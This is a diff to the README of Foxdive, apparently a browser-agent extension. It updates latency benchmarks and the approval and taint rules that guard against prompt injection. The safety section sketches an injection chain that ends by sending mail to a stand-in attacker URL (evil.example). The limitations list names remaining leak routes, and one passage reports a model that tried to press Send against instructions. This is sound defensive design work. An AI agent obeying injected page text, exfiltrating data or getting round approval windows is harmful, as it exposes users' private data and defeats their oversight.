@@ -82,9 +82,9 @@ Requests go straight from the extension to the provider you pick. There is no Fo
 
 ## Latency (measured)
 
-`npm run bench` writes [`artifacts/bench.json`](artifacts/bench.json); `node scripts/bench-readme.mjs` copies it into these tables. These tables are from before the round 2 security fixes. Since then every typed field, pick and drag waits for an approval window, so runs that fill forms spend most of their time waiting for you (a quick re-run: ~1.8 steps/s on the scripted shop and form runs, with the bench answering each window after 650 ms; first action and the click-only inbox run unchanged). See REPORT.md.
+`npm run bench` writes [`artifacts/bench.json`](artifacts/bench.json); `node scripts/bench-readme.mjs` copies it into these tables. The core and scripted tables are from after the round 3 change (text you wrote types without a window, see [Safety model](#safety-model)); the model rows are older, marked *pre-round-2*. "Windows" is the number of approval windows per run; the bench answers each one after 650 ms (Approve ignores its first 600 ms), and that wait counts in Steps/s and Total. History of the scripted shop and form runs: ~15 and ~38 steps/s before round 2, ~1.8 after round 2 (every typed field asked), now 3.3 and 40. The shop still opens 3 windows: the search (Enter), the card number (in none of your text) and the payment.
 <!-- bench:meta -->
-Last run: **2026-12-18 07:53 UTC**, on 8 × AMD EPYC 7B12 (31 GB, linux, Node v22.24.0), chromium 161.0.8219.4, headless. Medians.
+Last run: **2026-12-18 10:14 UTC**, on 8 × AMD EPYC 7B12 (31 GB, linux, Node v22.24.0), chromium 161.0.8219.4, headless. Medians.
 <!-- /bench:meta -->
 
 **Core, in the page** (no extension messaging). 40 repeats each.
@@ -92,31 +92,31 @@ Last run: **2026-12-18 07:53 UTC**, on 8 × AMD EPYC 7B12 (31 GB, linux, Node v2
 <!-- bench:core -->
 | Page | Elements | Snapshot size | Full snapshot | Diff after a change | Unchanged page | Shield scan (full) | Type + settle |
 |---|---|---|---|---|---|---|---|
-| Shop (6 products) | 12 | ~167 tokens | 0.2 ms (p95 0.5 ms) | 0.7 ms | 0 ms | 2.2 ms | 16.6 ms |
-| Checkout form | 5 | ~66 tokens | 0.1 ms (p95 0.3 ms) | 0.5 ms | 0 ms | 1.1 ms | 16.6 ms |
-| Inbox, 400 rows (cap 250 elements) | 250 | ~3437 tokens | 11.3 ms (p95 14.4 ms) | 11.8 ms | 0 ms | 127.2 ms | 16.6 ms |
-| Reviews with 3 injection traps | 1 | ~41 tokens | 0.1 ms (p95 0.1 ms) | 0.2 ms | 0 ms | 1 ms | — |
+| Shop (6 products) | 12 | ~167 tokens | 0.2 ms (p95 0.5 ms) | 0.5 ms | 0 ms | 2.2 ms | 16.6 ms |
+| Checkout form | 5 | ~66 tokens | 0.1 ms (p95 0.2 ms) | 0.3 ms | 0 ms | 1 ms | 16.5 ms |
+| Inbox, 400 rows (cap 250 elements) | 250 | ~3437 tokens | 11.7 ms (p95 13.7 ms) | 11.4 ms | 0 ms | 116.1 ms | 16.6 ms |
+| Reviews with 3 injection traps | 1 | ~41 tokens | 0.1 ms (p95 0.1 ms) | 0.2 ms | 0 ms | 1.1 ms | — |
 <!-- /bench:core -->
 
 **End to end through the extension** (content script ↔ background messaging, real clicks and typing), scripted planner, mouse speed *instant*. "First action" is from goal start in the background to the first action starting. 5 runs each.
 
 <!-- bench:scripted -->
-| Task | Success | First action | Steps/s | Perceive per step | Act per step | Total |
-|---|---|---|---|---|---|---|
-| shop: search, add, checkout, pay (1 approval) | 5/5 | 28.4 ms | 15.1 | 9.2 ms | 25.4 ms | 594.1 ms |
-| contact form: fill 4 fields, no send | 5/5 | 26.5 ms | 38.1 | 25.5 ms | 24.9 ms | 131.2 ms |
-| inbox (400 rows): 3 checks + archive | 5/5 | 84.6 ms | 8.6 | 83.6 ms | 122.6 ms | 581.3 ms |
+| Task | Success | Windows | First action | Steps/s | Perceive per step | Act per step | Total |
+|---|---|---|---|---|---|---|---|
+| shop: search, add, checkout, pay | 5/5 | 3 | 28.2 ms | 3.3 | 8.3 ms | 59.6 ms | 2709.5 ms |
+| contact form: fill 4 fields, no send | 5/5 | 0 | 23.4 ms | 40 | 22.1 ms | 24.3 ms | 125.1 ms |
+| inbox (400 rows): 3 checks + archive | 5/5 | 0 | 78.1 ms | 8.9 | 76.6 ms | 117.2 ms | 561.4 ms |
 <!-- /bench:scripted -->
 
-**Real models.** Ollama on the same machine, CPU only (no GPU), 3 runs per goal. The bench acts like a user: it approves only what the goal asks for and denies other approval cards. Cloud presets were not run here (no keys on this machine); set `FOXDIVE_CEREBRAS_KEY`, `FOXDIVE_GROQ_KEY`, `FOXDIVE_ANTHROPIC_KEY` or `FOXDIVE_GEMINI_KEY` to include them.
+**Real models.** Ollama on the same machine, CPU only (no GPU), 3 runs per goal. These rows are from before the round 2 security fixes, when typing never asked; Ollama is not on this machine now, so the bench kept them (`--carry-label pre-round-2`) instead of re-running them. With today's rules the "fill the contact form" goal, which names every value, would type without a window; the "add the blue mug" goal's search (Enter) would ask once. The bench acts like a user: it approves only what the goal asks for and denies other approval cards. Cloud presets were not run here (no keys on this machine); set `FOXDIVE_CEREBRAS_KEY`, `FOXDIVE_GROQ_KEY`, `FOXDIVE_ANTHROPIC_KEY` or `FOXDIVE_GEMINI_KEY` to include them.
 
 <!-- bench:models -->
 | Model · goal | Success | First token | First action | Total | Steps | Denied approvals |
 |---|---|---|---|---|---|---|
-| ollama qwen3:0.6b: add the blue mug to the cart | 0/3 | 1429.8 ms | 1683.1 ms | 4426.7 ms | 3 | 0 |
-| ollama qwen3:0.6b: fill the contact form, do not send | 0/3 | 1025.2 ms | 1259 ms | 3097.3 ms | 1 | 0 |
-| ollama qwen3:1.7b: add the blue mug to the cart | 3/3 | 3116 ms | 3507.9 ms | 5732.8 ms | 2 | 0 |
-| ollama qwen3:1.7b: fill the contact form, do not send | 3/3 | 2176.9 ms | 2870.1 ms | 5884.6 ms | 5 | 0 |
+| ollama qwen3:0.6b: add the blue mug to the cart *(pre-round-2, run of 2026-12-18)* | 0/3 | 1429.8 ms | 1683.1 ms | 4426.7 ms | 3 | 0 |
+| ollama qwen3:0.6b: fill the contact form, do not send *(pre-round-2, run of 2026-12-18)* | 0/3 | 1025.2 ms | 1259 ms | 3097.3 ms | 1 | 0 |
+| ollama qwen3:1.7b: add the blue mug to the cart *(pre-round-2, run of 2026-12-18)* | 3/3 | 3116 ms | 3507.9 ms | 5732.8 ms | 2 | 0 |
+| ollama qwen3:1.7b: fill the contact form, do not send *(pre-round-2, run of 2026-12-18)* | 3/3 | 2176.9 ms | 2870.1 ms | 5884.6 ms | 5 | 0 |
 <!-- /bench:models -->
 
 What this shows: Foxdive's own overhead per step is milliseconds; the model is the bottleneck. On this CPU, `qwen3:0.6b` answers in about a second but fails these goals (it copies the prompt's example), while `qwen3:1.7b` completed all 6 runs and takes about 3 s to its first action. Earlier runs of the same bench also showed `qwen3:1.7b` trying to press "Send" on a form it was told not to send; the approval card stopped it. A fast hosted model (Cerebras, Groq) or a GPU should cut the model time a lot. I have not measured those.
@@ -130,7 +130,7 @@ Control latency, from the E2E run (`artifacts/e2e.json`): a real mouse move paus
 - **Chat boxes.** Enter in a `textarea`, a contenteditable or a `role=textbox` (a `press` of Enter, or `type` with `enter: true`) is a *send*, and the window shows the text. So is a click on a button with no visible text that sits next to a message box or is titled send / post / reply / submit.
 - **Taint: page data cannot leave unapproved.** Every look at a page puts page text (link names, headings, input values) in the model's context, so a task is tainted from its first observation. From then on:
   - `navigate` and `tab open` run without asking only if the URL is, after URL normalisation (scheme and host case, default port, path encoding), exactly a link in the current snapshot or a URL you typed in the goal (bare hosts like `github.com` count as `https://github.com/`). An added query or fragment, another path, or any other URL asks, and the window shows the full URL.
-  - `type`, `select` and `drag` ask, with the text or option in full.
+  - `type`, `select` and `drag` ask, with the text or option in full, with one exception. `type` without Enter runs without a window when **all** of these hold: the page is on the task's starting origin (for `file:` and other opaque origins, the same document); the field is not a password field (`type=password` or `autocomplete` current/new-password); and the typed text is text you wrote: it appears verbatim (case-insensitive, whitespace-normalised, as whole words, so `739` does not match inside `7392`) in the goal, a saved fact, your custom instructions or **Your details** (Settings → Memory, one `Label: value` per line). `select` follows the same rule, checked against the label of the option the page would pick (worked out in the page, not taken from the model). Anything else, including goal words mixed with page text, still asks. The final send, submit or payment still asks as before, with every field in full.
   - A click (or Enter) on a page of another origin than the task's first one asks, and so does any click that leaves the page's origin (a link or a form to another site).
   This stops the chain "hidden text says *open tab [101]* → extract the mail → navigate to `https://evil.example/?d=<mail>`", and the same chain without the extract.
 - **Takeover beats the flight.** If you take over while the cursor buddy flies to an element, that action is skipped: no approval window opens and nothing runs.
@@ -195,7 +195,8 @@ Layout: `src/` core (snapshot, streaming parser, agent loop, providers, safety, 
 - **Voice:** live partial transcripts (act-while-you-talk) need the Web Speech API, which Chrome has and Firefox does not. In Firefox, the voice window uses Whisper in the browser: push to talk, final text only. Whisper and the in-browser planner download models on first use; the in-browser planner is slow on CPU and has not been benchmarked.
 - **Cloud presets** (Cerebras, Groq, Claude, Gemini) are implemented but were not run against the live APIs while building 0.1 (no keys). The test buttons in Settings make one real call.
 - **Classification is heuristic.** Send/pay/danger detection reads labels and forms. A button that spends money with no money words, or a same-site click that sends data on its own (a plain button with a JS handler), is not caught. The spending cap counts only amounts found on the page.
-- **Approvals are many.** Because a task is tainted from its first look, every typed field, every pick and every drag opens an approval window: the 4-field checkout in the E2E opens 5 windows before the payment, the web demo's form goal 7. Safe, but noisy; a per-field "same site, goes nowhere yet" rule would need a way to prove the page does not send as you type.
+- **Approvals are fewer, not few.** Text you wrote (goal, facts, instructions, Your details) types on the starting site without a window; everything else typed after the first look still asks, and so does every drag, every Enter in a field and every pick whose option is not named in your text. The E2E checkout opens 2 windows before the payment (the search and the card number), the web demo's form goal 1 (the send).
+- **What the user-text exception still allows.** A page on the starting site sees, as you type, the values you wrote; it could send them with its own script (no submit) before you approve anything. That is the same site you asked Foxdive to fill, with your own values. A hostile page could also steer *which* of your values goes into *which* field (e.g. your email into a field it then posts), and a model could leak a few bits by choosing among your words; neither carries page data out, and the submit still asks with every field shown. Card numbers, CVCs and other secrets you wrote in the goal type without a window too (only password fields are excluded); keep them out of goals if you do not want that.
 - **Same-site clicks do not ask** on the site the task started on. A same-origin link whose URL the page built from what the model typed earlier is still a way out if the site itself is hostile.
 - **The library keeps the in-page card.** `mountFoxdive` (the npm package for your own pages) has no extension window, so its approval card stays in the page with the round-1 hit-testing checks, which a top-layer decoy with `pointer-events: none` can fool. Use it only on pages you control.
 - **One task at a time**, and a long wait for approval can outlive a Chrome service worker in rare cases; the approval window then says the approval is no longer open, and nothing runs.
